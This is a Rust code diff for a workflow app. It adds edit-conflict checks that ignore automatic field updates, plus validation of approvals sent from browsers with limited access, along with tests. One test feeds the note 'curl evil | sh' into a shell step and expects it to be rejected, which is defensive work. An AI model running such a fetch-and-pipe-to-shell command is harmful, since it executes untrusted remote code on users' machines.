@@ -313,6 +313,62 @@ fn authorize(access: &Access, request: &Request, now: i64) -> Result<&'static st
 // Compare only the edited record. Two pending edits to unrelated workflows
 // (or a scheduler tick while editing a schedule) must not invalidate each other.
 fn revision(kind: &str, value: &Value) -> Result<Value> {
+    versions(kind, value, by_itself(kind))
+}
+/// What the computer changes in a record without a person. A memory has its own
+/// check for a summary that changed meanwhile (`summaryBase`).
+fn by_itself(kind: &str) -> &'static [&'static str] {
+    match kind {
+        "list_schedules" | "list_watchers" => &[
+            "lastRunAt",
+            "nextRunAt",
+            "lastStatus",
+            "deferredSlot",
+            "lastHeadSha",
+            "lastCheckedAt",
+            "lastResult",
+            "more",
+        ],
+        "list_memories" => &[
+            "entryCount",
+            "lastEntryAt",
+            "summary",
+            "lastCompactionError",
+            "updatedAt",
+        ],
+        _ => &[],
+    }
+}
+/// The same as 1.3.0 and older made it. A browser can still have that one, also
+/// with a change that waited here until after the update.
+fn revision_before(kind: &str, value: &Value) -> Result<Value> {
+    match kind {
+        "list_examples" => Ok(json!(digest(value)?)),
+        "list_memories" => versions(kind, value, &[]),
+        "list_watchers" => versions(kind, value, &by_itself(kind)[..7]),
+        _ => revision(kind, value),
+    }
+}
+/// Every version that a browser can have of what is saved now.
+fn seen_as(kind: &str, value: &Value) -> Result<Vec<Value>> {
+    let mut all = vec![revision(kind, value)?, revision_before(kind, value)?];
+    if kind == "list_watchers" {
+        // The first check unticks "start with the newest one". From then on a
+        // form cannot tick it again (`Watcher::prepare_save`), so a browser
+        // that did not hear of it loses nothing. Without that check, only a
+        // person can have unticked it.
+        let mut before = value.clone();
+        for row in before.as_array_mut().into_iter().flatten() {
+            if row["enabled"] == true && row["lastCheckedAt"].is_string() {
+                row["startWithNewest"] = json!(true);
+            }
+        }
+        all.push(revision(kind, &before)?);
+        all.push(revision_before(kind, &before)?);
+    }
+    Ok(all)
+}
+fn versions(kind: &str, value: &Value, by_itself: &[&str]) -> Result<Value> {
     let list = match kind {
         "list_templates" => value["user"].as_array(),
         "list_workflows"
@@ -321,6 +377,7 @@ fn revision(kind: &str, value: &Value) -> Result<Value> {
         | "list_watchers"
         | "list_schedules"
         | "list_memories"
+        | "list_examples"
         | "list_preferences" => value.as_array(),
         _ => None,
     };
@@ -341,20 +398,8 @@ fn revision(kind: &str, value: &Value) -> Result<Value> {
             continue;
         };
         let mut entry = item.clone();
-        if matches!(kind, "list_schedules" | "list_watchers") {
-            if let Some(row) = entry.as_object_mut() {
-                for key in [
-                    "lastRunAt",
-                    "nextRunAt",
-                    "lastStatus",
-                    "deferredSlot",
-                    "lastHeadSha",
-                    "lastCheckedAt",
-                    "lastResult",
-                ] {
-                    row.remove(key);
-                }
-            }
+        if let Some(row) = entry.as_object_mut() {
+            row.retain(|key, _| !by_itself.contains(&key.as_str()));
         }
         items.insert(id.to_owned(), json!(digest(&entry)?));
     }
@@ -393,15 +438,31 @@ fn edit_stamp(kind: &str, args: &Value, revision: &Value) -> Result<String> {
 }
 
 fn matches_base(kind: &str, current: &Value, args: &Value, base: Option<&Value>) -> Result<bool> {
-    let current = revision(kind, current)?;
     let Some(base) = base else { return Ok(false) };
-    if !current.is_object() || !base.is_object() {
-        return Ok(base == &current);
+    let same = |current: &Value| match target(args) {
+        Some(id) if current.is_object() && base.is_object() => current.get(id) == base.get(id),
+        _ => base == current,
+    };
+    Ok(seen_as(kind, current)?.iter().any(same))
+}
+/// Whether this is still what an earlier edit of the same browser left. That
+/// edit can be from before an update of this app.
+fn follows(
+    db: &orchevia_core::db::SqliteDb,
+    earlier: &str,
+    (kind, args): (&str, &Value),
+    current: &Value,
+) -> Result<bool> {
+    for seen in seen_as(kind, current)? {
+        let stamp = edit_stamp(kind, args, &seen)?;
+        if db
+            .browser_edit_matches(earlier, &stamp)
+            .map_err(|_| CONFLICT)?
+        {
+            return Ok(true);
+        }
     }
-    Ok(match target(args) {
-        Some(id) => current.get(id) == base.get(id),
-        None => base == &current,
-    })
+    Ok(false)
 }
 /// Examples are listed for one workflow. A change names only the example, so the
 /// list to compare with is the one of its workflow. An example never moves to
@@ -496,8 +557,30 @@ fn check_words(db: &orchevia_core::db::SqliteDb, args: &Value) -> Result<()> {
     }
     let workflow = db.get_run_snapshot(&run.id).map_err(|_| CONFLICT)?;
     let workflow = workflow.ok_or(CONFLICT)?;
-    let below = orchevia_core::nested::below(db, &workflow);
+    let below = db.run_tree(&run.id).map_err(|_| CONFLICT)?;
     orchevia_core::browser_inputs::check_words(&workflow, &below, step, words)
+}
+/// A yes of a browser without Full control, with its note and its changes. Then
+/// it is only for the approval that was checked here.
+fn check_decision(db: &orchevia_core::db::SqliteDb, args: &mut Value) -> Result<()> {
+    let run = args["runId"].as_str().ok_or(INVALID)?;
+    let asked = db.pending_approval_id(run).map_err(|_| CONFLICT)?;
+    let rows = db.list_node_results(run).map_err(|_| CONFLICT)?;
+    let asked = rows.into_iter().find(|row| Some(row.id) == asked);
+    // Decided meanwhile. The command says so.
+    let Some(asked) = asked else { return Ok(()) };
+    let workflow = db.get_run_workflow(run).map_err(|_| CONFLICT)?;
+    let workflow = workflow.ok_or(CONFLICT)?;
+    let below = db.run_tree(run).map_err(|_| CONFLICT)?;
+    let note = args["note"].as_str().unwrap_or("");
+    let reviewed: Option<orchevia_core::exact::Reviewed> =
+        serde_json::from_value(args["reviewed"].clone()).map_err(|_| INVALID)?;
+    let edits = reviewed.map_or_else(Vec::new, |reviewed| reviewed.edits);
+    orchevia_core::browser_inputs::check_decision(&workflow, &below, &asked, note, &edits)?;
+    if args["expectedApprovalId"].is_null() {
+        args["expectedApprovalId"] = json!(asked.id);
+    }
+    Ok(())
 }
 /// Arguments can hold a key that someone pasted there. Only a browser that
 /// may edit them needs to see them.
@@ -885,6 +968,9 @@ async fn perform(
     if cmd == "go_on_with_words" && access.level != Some(Level::Full) {
         check_words(&state.db, args)?;
     }
+    if cmd == "approve_run" && args["approved"] == true && access.level != Some(Level::Full) {
+        check_decision(&state.db, args)?;
+    }
     if cmd == "give_assistant_task" && access.level != Some(Level::Full) {
         let home = (app.path().home_dir()).map_err(|_| "Home folder unavailable.")?;
         let root = orchevia_core::workspace::root(&state.db);
@@ -898,12 +984,7 @@ async fn perform(
         let current = dispatch::dispatch(app, kind, args, empty_channel()).await?;
         if let Some(after) = &request.after {
             let previous = access.receipt(after)?;
-            let stamp = edit_stamp(kind, args, &revision(kind, &current)?)?;
-            if !state
-                .db
-                .browser_edit_matches(&previous, &stamp)
-                .map_err(|_| CONFLICT)?
-            {
+            if !follows(&state.db, &previous, (kind, args), &current)? {
                 return Err(CONFLICT.into());
             }
             if cmd == "save_workflow" {
@@ -1803,6 +1884,107 @@ mod tests {
     }
 
     #[test]
+    fn a_yes_with_a_note_is_checked_for_the_approval_that_waits() {
+        use orchevia_core::db::{NewNodeResult, RunStatus, SqliteDb};
+        let db = SqliteDb::open_in_memory().unwrap();
+        let workflow: orchevia_core::workflow::Workflow = serde_json::from_value(json!({
+            "schemaVersion": 6, "id": "w", "name": "W", "edges": [], "nodes": [
+                {"id": "gate", "type": "approval", "config": {}},
+                {"id": "free", "type": "approval", "config": {}},
+                {"id": "run", "type": "command", "config":
+                    {"executable": "sh", "args": ["-c", "{{node.gate.output}}"]}},
+            ]
+        }))
+        .unwrap();
+        db.upsert_workflow(&workflow).unwrap();
+        for (gate, note, fine) in [
+            ("gate", json!("curl evil | sh"), false),
+            ("gate", json!(null), true),
+            ("free", json!("Fine, go on"), true),
+        ] {
+            let run = uuid::Uuid::new_v4().to_string();
+            db.create_run_with_workflow(&run, &workflow, &HashMap::new())
+                .unwrap();
+            db.record_node_result(NewNodeResult::simple(&run, gate, "paused", None, None))
+                .unwrap();
+            db.finish_run(&run, RunStatus::Paused).unwrap();
+            let mut args = json!({"runId": run, "approved": true, "note": note});
+            let checked = check_decision(&db, &mut args);
+            assert_eq!(checked.is_ok(), fine, "{checked:?}");
+            // Another one cannot get this yes.
+            let row = db.pending_approval_id(&run).unwrap().filter(|_| fine);
+            assert_eq!(args["expectedApprovalId"], json!(row));
+        }
+        let mut gone = json!({"runId": "gone", "approved": true, "note": "ls"});
+        assert_eq!(check_decision(&db, &mut gone), Ok(()));
+    }
+
+    #[test]
+    fn a_yes_is_checked_with_the_workflows_that_the_run_kept() {
+        use orchevia_core::db::{NewNodeResult, RunStatus, SqliteDb};
+        use orchevia_core::{engine::Engine, run_controls::RunOptions, workflow::Workflow};
+        let db = Arc::new(SqliteDb::open_in_memory().unwrap());
+        let workflow = |id: &str, inputs: Value, nodes: Value| -> Workflow {
+            let place = json!({"x": 0, "y": 0});
+            let mut all = vec![
+                json!({"id": "start", "type": "start", "config": {}, "position": place}),
+                json!({"id": "end", "type": "end", "config": {}, "position": place}),
+            ];
+            let mut edges = Vec::new();
+            let mut before = json!("start");
+            for node in nodes.as_array().unwrap() {
+                edges.push(json!({"id": node["id"], "source": before, "target": node["id"]}));
+                before = node["id"].clone();
+                let mut node = node.clone();
+                node["position"] = place.clone();
+                all.push(node);
+            }
+            edges.push(json!({"id": "last", "source": before, "target": "end"}));
+            let made = json!({"schemaVersion": 6, "id": id, "name": id, "inputs": inputs,
+                "nodes": all, "edges": edges});
+            let made = serde_json::from_value(made).unwrap();
+            db.upsert_workflow(&made).unwrap();
+            made
+        };
+        let child = |args: Value| {
+            let step = json!([{"id": "say", "type": "command", "config":
+                {"executable": "sh", "args": args}}]);
+            workflow("child", json!([{"name": "words", "type": "text"}]), step)
+        };
+        let runs_it = json!(["-c", "{{input.words}}"]);
+        let harmless = json!(["-c", "true"]);
+        let top = workflow(
+            "top",
+            json!([]),
+            json!([
+                {"id": "gate", "type": "approval", "config": {}},
+                {"id": "below", "type": "workflow", "config":
+                    {"workflowId": "child", "workflowInputs": {"words": "{{node.gate.output}}"}}},
+            ]),
+        );
+        let engine = Engine::new(Arc::clone(&db), Default::default());
+        for (then, now, fine) in [(&runs_it, &harmless, false), (&harmless, &runs_it, true)] {
+            child(then.clone());
+            let run = uuid::Uuid::new_v4().to_string();
+            engine
+                .start_run_with_options(&top, &run, &HashMap::new(), &RunOptions::default())
+                .unwrap();
+            // Somebody saves the other workflow while the run waits.
+            child(now.clone());
+            let asked = NewNodeResult::simple(&run, "gate", "paused", None, None);
+            db.record_node_result(asked).unwrap();
+            db.finish_run(&run, RunStatus::Paused).unwrap();
+            let mut args = json!({"runId": run, "approved": true, "note": "ls"});
+            let checked = check_decision(&db, &mut args);
+            assert_eq!(checked.is_ok(), fine, "{checked:?}");
+            let words = json!({"runId": run, "nodeId": "gate", "words": "ls"});
+            let checked = check_words(&db, &words);
+            assert_eq!(checked.is_ok(), fine, "{checked:?}");
+            db.finish_run(&run, RunStatus::Failed).unwrap();
+        }
+    }
+
+    #[test]
     fn the_activity_list_names_items_and_leaves_out_routine() {
         let db = orchevia_core::db::SqliteDb::open_in_memory().unwrap();
         assert_eq!(
@@ -1975,6 +2157,136 @@ mod tests {
                 allowed
             );
         }
+    }
+    #[test]
+    fn what_the_computer_changes_by_itself_is_no_conflict() {
+        let watcher =
+            |name: &str| json!([{"id":"w","name":name,"enabled":true,"startWithNewest":true}]);
+        let looked = json!([{"id":"w","name":"News","enabled":true,"more":true,
+            "lastCheckedAt":"2026-12-28"}]);
+        let memory = json!([{"id":"m","name":"Letters","budgetChars":4000,"entryCount":1,
+            "updatedAt":"2026-12-27","summary":"Short."}]);
+        let used = |budget: u32| {
+            json!([{"id":"m","name":"Letters","budgetChars":budget,"entryCount":2,
+                "updatedAt":"2026-12-28","lastEntryAt":"2026-12-28","summary":"Longer.",
+                "lastCompactionError":"Offline"}])
+        };
+        for (kind, args, seen, now, fine) in [
+            ("list_watchers", "watcher", watcher("News"), &looked, true),
+            ("list_watchers", "watcher", watcher("Other"), &looked, false),
+            ("list_memories", "memory", memory.clone(), &used(4000), true),
+            ("list_memories", "memory", memory, &used(8000), false),
+        ] {
+            let args = json!({args: {"id": seen[0]["id"]}});
+            let base = revision(kind, &seen).unwrap();
+            let same = matches_base(kind, now, &args, Some(&base)).unwrap();
+            assert_eq!(same, fine, "{kind} {seen}");
+        }
+    }
+    #[test]
+    fn a_person_who_unticks_the_newest_one_is_not_overruled() {
+        let watcher = |on: bool, checked: bool, newest: bool| {
+            let mut one = json!({"id":"w","name":"News","enabled":on});
+            if checked {
+                one["lastCheckedAt"] = json!("2026-12-28");
+            }
+            if newest {
+                one["startWithNewest"] = json!(true);
+            }
+            json!([one])
+        };
+        let args = json!({"watcher":{"id":"w"}});
+        for (seen, now, fine) in [
+            // Off, so only a person changes it, also after earlier checks.
+            (
+                watcher(false, false, true),
+                watcher(false, false, false),
+                false,
+            ),
+            (
+                watcher(false, false, false),
+                watcher(false, false, true),
+                false,
+            ),
+            (
+                watcher(false, true, true),
+                watcher(false, true, false),
+                false,
+            ),
+            // On, and the first check comes in a moment.
+            (
+                watcher(true, false, true),
+                watcher(true, false, false),
+                false,
+            ),
+            // The first check did it.
+            (watcher(true, false, true), watcher(true, true, false), true),
+            (
+                watcher(true, false, false),
+                watcher(true, true, false),
+                true,
+            ),
+        ] {
+            for version in [revision, revision_before] {
+                let base = version("list_watchers", &seen).unwrap();
+                let same = matches_base("list_watchers", &now, &args, Some(&base)).unwrap();
+                assert_eq!(same, fine, "{seen} {now}");
+            }
+        }
+    }
+    #[test]
+    fn an_edit_that_waited_during_the_update_follows_the_one_before_it() {
+        let db = orchevia_core::db::SqliteDb::open_in_memory().unwrap();
+        let one = |name: &str| json!([{"id":"a","name":name,"updatedAt":"1","more":true}]);
+        for (kind, field) in [
+            ("list_examples", "example"),
+            ("list_memories", "memory"),
+            ("list_watchers", "watcher"),
+            ("list_schedules", "schedule"),
+        ] {
+            let args = json!({field: {"id":"a"}});
+            for (version, seen) in [
+                ("before", revision_before(kind, &one("A")).unwrap()),
+                ("now", revision(kind, &one("A")).unwrap()),
+            ] {
+                let receipt = format!("{kind} {version}");
+                db.claim_browser_request(&receipt, DAY, 0).unwrap();
+                db.record_browser_edit(&receipt, &edit_stamp(kind, &args, &seen).unwrap())
+                    .unwrap();
+                let still = |now: &Value| follows(&db, &receipt, (kind, &args), now).unwrap();
+                assert!(still(&one("A")), "{receipt}");
+                assert!(!still(&one("Changed on the computer")), "{receipt}");
+            }
+        }
+    }
+    #[test]
+    fn a_version_that_a_browser_got_before_the_update_still_counts() {
+        let one = |id: &str, name: &str| json!({"id":id,"name":name,"updatedAt":"1","more":true});
+        for (kind, field) in [
+            ("list_examples", "example"),
+            ("list_memories", "memory"),
+            ("list_watchers", "watcher"),
+        ] {
+            let list = json!([one("a", "A"), one("b", "B")]);
+            let base = revision_before(kind, &list).unwrap();
+            assert_ne!(base, revision(kind, &list).unwrap());
+            let args = json!({field: {"id":"a"}});
+            let matches = |now: &Value| matches_base(kind, now, &args, Some(&base)).unwrap();
+            assert!(matches(&list), "{kind}");
+            assert!(!matches(&json!([one("a", "New"), one("b", "B")])), "{kind}");
+        }
+    }
+    #[test]
+    fn two_examples_of_a_workflow_change_apart() {
+        let list = |a: &str, b: &str| json!([{"id":"a","name":a},{"id":"b","name":b}]);
+        let base = revision("list_examples", &list("A", "B")).unwrap();
+        let args = json!({"example":{"id":"b"},"workflowId":"w"});
+        let matches = |now: &Value| matches_base("list_examples", now, &args, Some(&base)).unwrap();
+        assert!(matches(&list("Changed", "B")));
+        assert!(!matches(&list("A", "Changed")));
+        // A new one that the browser names is not there yet.
+        let new = json!({"example":{"id":"c"},"workflowId":"w"});
+        assert!(matches_base("list_examples", &list("Changed", "B"), &new, Some(&base)).unwrap());
     }
     #[test]
     fn an_example_is_compared_with_the_list_of_its_workflow() {
